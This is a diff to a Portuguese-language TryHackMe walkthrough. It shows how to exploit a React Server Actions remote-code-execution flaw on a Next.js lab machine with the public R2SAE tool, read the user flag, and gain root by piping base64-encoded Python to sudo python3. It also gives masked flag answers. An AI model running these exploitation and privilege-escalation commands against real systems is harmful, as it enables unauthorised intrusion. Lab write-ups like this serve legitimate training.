@@ -6,12 +6,17 @@ Use a Kali local conectada à VPN do TryHackMe. Inicie a **Lab Machine** e subst
 
 ```bash
 export TARGET='IP_DA_LAB_MACHINE'
+```
+
+## Tarefa 1, pergunta 1 - What is the user flag?
+
+### Identificar o serviço e confirmar a execução remota
+
+```bash
 curl -I "http://$TARGET:3000/"
 ```
 
 Na resposta, `X-Powered-By: Next.js` confirma o framework. A página de contato é predominantemente visual; não é necessário preencher seu formulário para alcançar as flags.
-
-## 1. Confirmar a execução remota
 
 Usamos a ferramenta pública [R2SAE, de sammwyy](https://github.com/sammwyy/R2SAE), para testar a falha de React Server Actions. Na Kali, verifique se o módulo Python `requests` está instalado; se faltar, instale o pacote `python3-requests` pelo APT. Faça o teste somente contra a VM da sala:
 
@@ -33,9 +38,13 @@ python3 /tmp/r2sae/r2sae.py --no-banner exec \
   "http://$TARGET:3000" -c 'cat /home/daniel/user.txt'
 ```
 
-Envie o valor lido como primeira resposta da sala.
+O arquivo `user.txt` contém a primeira resposta da sala.
 
-## 2. Testar a permissão elevada e ler a flag root
+Resposta: `THM{R34...}`
+
+## Tarefa 1, pergunta 2 - What is the root flag?
+
+### Testar a permissão elevada e ler a flag root
 
 No laboratório, `daniel` consegue executar `/usr/bin/python3` com `sudo`. A ferramenta R2SAE insere o comando em uma cadeia JavaScript delimitada por aspas simples; usar outra aspa simples dentro do comando pode quebrar o payload. Para manter o código Python sem aspas no comando transmitido, codifique-o em Base64 e faça o Python ler o script pela entrada padrão.
 
@@ -57,14 +66,9 @@ python3 /tmp/r2sae/r2sae.py --no-banner exec \
   -c "echo $ROOT_CODE|base64 -d|sudo /usr/bin/python3"
 ```
 
-Envie o valor retornado no segundo campo da sala.
+O valor retornado pelo comando é a segunda resposta da sala.
 
-## Perguntas e respostas mascaradas
-
-| Tarefa | # | Pergunta | Resposta mascarada |
-| --- | --- | --- | --- |
-| 1 | 1 | What is the user flag? | `THM{R34...}` |
-| 1 | 2 | What is the root flag? | `THM{Pr1...}` |
+Resposta: `THM{Pr1...}`
 
 ## Arquivos auxiliares
 
